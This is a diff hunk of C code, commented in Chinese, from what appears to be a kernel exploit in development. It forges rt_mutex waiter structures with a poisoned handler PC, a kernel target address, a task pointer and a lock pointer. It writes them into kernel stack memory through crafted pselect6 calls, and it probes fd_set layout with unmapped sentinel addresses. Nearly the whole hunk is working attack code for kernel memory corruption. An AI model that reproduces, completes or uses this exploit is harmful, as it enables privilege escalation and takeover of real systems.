@@ -2868,6 +2868,50 @@ static void stamp_waiter(void)
         *(uint64_t *)(_hb + 0x50) = 0xdead0000dead0000ULL;  /* handler = 毒 PC */
         *(uint64_t *)(_hb + 0x58) = 0;             /* err_handler */
         *(uint32_t *)(_hb + 0x60) = 0x0A;          /* INET6_PROTO_NOPOLICY|FINAL */
+        if (getenv("G12_HIJACK3")) {
+            /* ★A576: 先量 size（pselect 会把 res_in 位图写回用户 in 缓冲 ⇒ 变长字节数 = FDS_BYTES(n)），
+             * 再按实测 size 把「内核镜像」整块写进 bits：bits+k 对应 waiter-0x08+k。
+             * 这样不依赖任何 size 假设。 */
+            static unsigned char img[1024];
+            size_t _sz = 0, _k;
+            uint64_t _bits = g_stack_base + 0x3cd8UL;       /* = waiter-0x08 */
+            uint64_t _bufa4 = g_stack_base + 0x3c60UL;      /* 盖章基址 */
+            uint64_t _lk4 = _bufa4 + 0x28UL;
+            uint64_t _pr4 = _bufa4 + 0xC8UL;
+            uint64_t _tg4 = 0xffffff800ac2df48ULL + 17ULL * 8ULL;
+            memset(img, 0xAA, sizeof img);
+            { struct timeval _tv; _tv.tv_sec = 0; _tv.tv_usec = 0;
+              syscall(SYS_pselect6, 320, img, (void *)0, (void *)0, &_tv, (void *)0); }
+            for (_k = 0; _k < 512; _k++) if (img[_k] != 0xAA) _sz = _k + 1;
+            { char _b3[120]; snprintf(_b3, sizeof _b3, "measure size=%zu bits=%llx lk=%llx",
+                _sz, (unsigned long long)_bits, (unsigned long long)_lk4); mark(_b3); }
+            if (_sz >= 8 && _sz <= 300) {
+                size_t _lim = _sz * 3;
+                memset(img, 0, sizeof img);
+                if (_lim > 0x08 + 8) *(uint64_t *)(img + 0x08) = _pr4;   /* waiter.pc */
+                if (_lim > 0x10 + 8) *(uint64_t *)(img + 0x10) = 0;      /* rb_right = 0 */
+                if (_lim > 0x18 + 8) *(uint64_t *)(img + 0x18) = _tg4;   /* rb_left = 目标 */
+                if (_lim > 0x38 + 8) *(uint64_t *)(img + 0x38) = (uint64_t)g_task;  /* task */
+                if (_lim > 0x40 + 8) *(uint64_t *)(img + 0x40) = _lk4;   /* lock */
+                if (_lim > 0x48 + 4) *(uint32_t *)(img + 0x48) = 110;    /* prio */
+                { struct timeval _tv2; _tv2.tv_sec = 0; _tv2.tv_usec = 0;
+                  long _r2 = syscall(SYS_pselect6, 320, img, img + _sz, img + 2 * _sz, &_tv2, (void *)0);
+                  char _b4[128]; snprintf(_b4, sizeof _b4, "ps-fix3 r=%ld sz=%zu", _r2, _sz); mark(_b4); }
+            }
+        }
+        if (getenv("G12_PROBE_SIZE")) {
+            /* ★A576: 测 fd_set 的 size —— 三个候选布局各放一个未映射哨兵，
+             * 谁被当成 waiter->lock 读出，fault 地址就说明真实 size。
+             *   size=0x28: out 基址=bits+0x28 ⇒ waiter+0x38 = out+0x18 ⇒ 用户 _hb+0x40
+             *   size=0x20: out 基址=bits+0x20 ⇒ waiter+0x38 = out+0x20 ⇒ 用户 _hb+0x48
+             *   size=0x30: out 基址=bits+0x30 ⇒ waiter+0x38 = out+0x10 ⇒ 用户 _hb+0x38 */
+            memset(_hb, 0, sizeof _hb);
+            *(uint64_t *)(buf + 0xB8) = 0;          /* 清掉 MCAST 的 lk，只让修正写决定 */
+            *(uint64_t *)(_hb + 0x40) = 0xdea00028ULL;
+            *(uint64_t *)(_hb + 0x48) = 0xdea00020ULL;
+            *(uint64_t *)(_hb + 0x38) = 0xdea00030ULL;
+            mark("probe-size-armed");
+        }
         { int _ok = 0;   /* ★A575: 先把 max_fds 撑到 ≥320，否则 core_sys_select 把 n 截断，尾部字段不会被拷贝 */
           if (getenv("G12_FIX_OPEN")) { int _oi; for (_oi = 0; _oi < 360; _oi++) if (open("/dev/null", O_RDONLY) >= 0) _ok++; }
           mark("ps-fix-open");
